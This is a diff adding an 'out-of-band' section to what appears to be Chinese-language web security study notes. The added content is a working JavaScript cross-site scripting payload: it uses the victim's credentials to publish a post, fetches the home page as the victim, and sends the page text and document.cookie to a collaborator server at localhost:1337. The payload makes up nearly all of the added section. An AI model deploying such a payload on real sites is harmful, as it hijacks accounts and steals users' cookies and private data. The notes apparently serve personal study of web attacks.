@@ -349,3 +349,39 @@ script 与 innerHTML 动态插入
         - 此时拼接内容若设置遍历序列 `../../` 将被浏览器进行规范化，突破客户端 JS 代码的固定路径限制。可用于客户端重定向
 
 - `window.open()`打开新窗口需手动交互
+
+# 更新
+
+## web 带外
+
+### fetch 承诺链
+
+```js
+/**
+ * fetch(..., {credentials: 'include'}) 同源携带凭据
+ * .then(() => ...) 空参数等待承诺兑现
+ * .then(response => response.text()) 响应文本仍为承诺 
+ * fetch(..., {mode: 'no-cors'}) 无预检，直接发送而不读取
+ * 
+ * 1. 设置帖子为公开
+ * 2. 访问主页的公开数据，并取得页面文本
+ * 3. 发送页面文本到协作服务器，直接发送整个页面，并不尝试解析
+ */
+fetch("/publish", {
+    method: 'POST',
+    credentials: 'include',
+    mode: 'no-cors',
+})
+.then(() => fetch("/", {credentials: 'include'}))
+.then(response => response.text())
+.then(text => {
+    fetch('http://localhost:1337/', {
+        method: 'POST',
+        mode: 'no-cors',
+        body: new URLSearchParams({
+            'page': text,
+            'cookie': document.cookie,
+        })
+    })
+}) 
+```
